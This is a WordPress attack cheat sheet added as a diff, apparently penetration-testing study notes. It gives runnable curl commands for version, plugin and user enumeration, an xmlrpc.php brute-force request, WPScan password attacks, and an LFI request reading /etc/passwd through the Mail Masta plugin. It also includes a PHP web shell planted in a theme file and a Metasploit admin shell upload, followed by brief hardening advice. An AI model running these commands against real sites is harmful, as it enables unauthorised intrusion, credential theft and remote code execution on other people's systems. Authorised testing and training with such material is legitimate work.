@@ -1,0 +1,129 @@
+==================================================================
+ATTACKING WORDPRESS -- CHEAT SHEET
+Enumeration | WPScan | Plugin Exploitation | Theme Editor RCE | Metasploit
+==================================================================
+
+##################################################################
+# 1. STRUCTURE / RECON TARGETS
+##################################################################
+# webroot: /var/www/html
+# wp-config.php  -> DB creds, auth keys/salts, table prefix (HIGH VALUE via LFI/traversal)
+# wp-content/    -> plugins/, themes/, uploads/
+# wp-includes/   -> core files (certs, fonts, JS, widgets)
+# xmlrpc.php     -> legacy remote API, fast login-brute target
+# login page: /wp-admin/login.php | /wp-admin/wp-login.php | /login.php | /wp-login.php (can be renamed)
+
+# User roles (least -> most powerful):
+# Subscriber -> Contributor -> Author -> Editor -> Administrator (needed for Theme Editor RCE)
+
+##################################################################
+# 2. CORE VERSION ENUMERATION
+##################################################################
+curl -s -X GET http://TARGET | grep '<meta name="generator"'
+# -> <meta name="generator" content="WordPress 5.3.3" />
+# also leaks via ?ver=X.X.X on CSS/JS, and readme.html on older installs
+
+##################################################################
+# 3. PLUGINS & THEMES ENUMERATION
+##################################################################
+# Passive:
+curl -s -X GET http://TARGET | sed 's/href=/\n/g' | sed 's/src=/\n/g' | grep 'wp-content/plugins/*' | cut -d"'" -f2
+
+# Active (directory/file probe):
+curl -I -X GET http://TARGET/wp-content/plugins/<name>
+# 301/200 = exists ; 404 Not Found = does not exist
+
+##################################################################
+# 4. DIRECTORY INDEXING (deactivated != removed)
+##################################################################
+curl -s -X GET http://TARGET/wp-content/plugins/<name>/ | html2text
+
+##################################################################
+# 5. USER ENUMERATION
+##################################################################
+# Method 1 -- author parameter (admin usually = user ID 1)
+curl -s -I http://TARGET/?author=1      # 301 Location: .../author/<name>/  -> valid
+curl -s -I http://TARGET/?author=100    # 404 Not Found                     -> invalid
+
+# Method 2 -- REST JSON endpoint (full list pre-4.7.1; existence-only after)
+curl http://TARGET/wp-json/wp/v2/users | jq
+
+##################################################################
+# 6. LOGIN / BRUTE FORCE
+##################################################################
+# xmlrpc.php is faster than wp-login.php (one POST per attempt, no page render)
+curl -X POST -d "<methodCall><methodName>wp.getUsersBlogs</methodName><params><param><value>USER</value></param><param><value>PASS</value></param></params></methodCall>" http://TARGET/xmlrpc.php
+# valid creds   -> <value><struct><member><name>isAdmin</name>...
+# invalid creds -> <fault>...403...Incorrect username or password.
+
+##################################################################
+# 7. WPSCAN
+##################################################################
+gem install wpscan
+wpscan --hh                                                    # full usage menu
+wpscan --url http://TARGET --enumerate --api-token <token>      # full scan (plugins/themes/users/media/backups)
+wpscan --url http://TARGET --enumerate vp                       # vulnerable plugins only
+wpscan --url http://TARGET --enumerate u                        # users only
+wpscan --password-attack xmlrpc -t 20 -U user1,user2 -P pass.txt --url http://TARGET
+
+##################################################################
+# 8. EXPLOITING A VULNERABLE PLUGIN (example: Mail Masta 1.0)
+##################################################################
+curl http://TARGET/wp-content/plugins/mail-masta/inc/campaign/count_of_send.php?pl=/etc/passwd
+# unauthenticated LFI -- chase every exploit-db/WPVulnDB link WPScan gives you
+
+##################################################################
+# 9. RCE VIA THEME EDITOR (admin creds required)
+##################################################################
+# Appearance > Theme Editor > pick an INACTIVE theme (never the live one) > 404.php:
+<?php
+system($_GET['cmd']);
+/* ... keep the rest of the original template ... */
+
+curl -X GET "http://TARGET/wp-content/themes/twentyseventeen/404.php?cmd=id"
+
+##################################################################
+# 10. METASPLOIT (admin creds -> shell)
+##################################################################
+msfconsole
+msf5 > use exploit/unix/webapp/wp_admin_shell_upload
+msf5 exploit(...) > set rhosts TARGET
+msf5 exploit(...) > set username admin
+msf5 exploit(...) > set password <password>
+msf5 exploit(...) > set vhost <vhost-if-any>
+msf5 exploit(...) > set lhost <attacker ip>
+msf5 exploit(...) > run
+
+##################################################################
+# 11. HARDENING (for the report)
+##################################################################
+# Keep core/plugins/themes updated; vet extensions (reviews, installs, last update)
+# Remove (don't just deactivate) unused plugins/themes
+# Security plugin: Sucuri / iThemes Security / Wordfence
+# Rename/disable default admin account, enforce strong passwords + 2FA, least privilege
+# Disable user enumeration, rate-limit logins, relocate/rename wp-login.php
+
+==================================================================
+# DECISION GUIDE
+==================================================================
+
+Page source shows a WordPress meta generator tag or ?ver= strings
+  -> Version enumeration -> cross-reference against known core CVEs
+
+A plugin/theme path returns 301/200 instead of 404
+  -> Confirm it's active, then check WPScan/exploit-db for known vulns in that plugin
+
+A plugin directory lists files when browsed directly
+  -> Directory indexing: walk it for config files, readme.txt (often reveals version)
+
+?author=N redirects to a real profile, or /wp-json/wp/v2/users returns names
+  -> Build a username list for xmlrpc.php or wpscan brute-force
+
+WPScan reports an outdated/vulnerable plugin with a public CVE/PoC
+  -> Go straight to the exploit-db/WPVulnDB link; LFI/SQLi are common and fast
+
+You have valid admin credentials
+  -> Theme Editor RCE (manual) or wp_admin_shell_upload (Metasploit) -- pick
+     whichever fits the engagement (manual = quieter, MSF = faster)
+
+==================================================================
